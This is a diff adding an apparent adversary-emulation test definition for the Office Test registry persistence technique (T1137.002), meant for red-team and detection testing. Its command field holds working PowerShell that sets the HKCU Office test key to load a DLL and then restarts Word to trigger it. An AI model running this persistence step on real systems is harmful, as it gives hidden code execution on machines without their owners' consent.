@@ -1,0 +1,13 @@
+{
+  "ID": "T1137.002",
+  "Title": "Office Application Startup: Office Test",
+  "Description": "Adversaries leverage the undocumented Office Test registry key to configure an arbitrary DLL to be loaded and executed every time an Office application starts, achieving persistence.",
+  "atomic_tests": [
+    {
+      "title": "Office Application Startup Test Persistence (HKCU)",
+      "auto_generated_guid": "c3e35b58-fe1c-480b-b540-7600fb612563",
+      "description": "Sets the HKCU Office Test registry key to point to a malicious DLL matching the installed Office bitness, then restarts Word to trigger DLL execution.",
+      "command": "$wdApp = New-Object -COMObject \"Word.Application\"\nif(-not $wdApp.path.contains(\"Program Files (x86)\"))  \n{\n  Write-Host \"64-bit Office\"\n  reg add \"HKEY_CURRENT_USER\\Software\\Microsoft\\Office test\\Special\\Perf\" /t REG_SZ /d \"PathToAtomicsFolder\\T1137.002\\bin\\officetest_x64.dll\" /f       \n}\nelse{\n  Write-Host \"32-bit Office\"\n  reg add \"HKEY_CURRENT_USER\\Software\\Microsoft\\Office test\\Special\\Perf\" /t REG_SZ /d \"PathToAtomicsFolder\\T1137.002\\bin\\officetest_x86.dll\" /f\n}\nStop-Process -Name \"WinWord\" \nStart-Process \"WinWord\"\n"
+    }
+  ]
+}
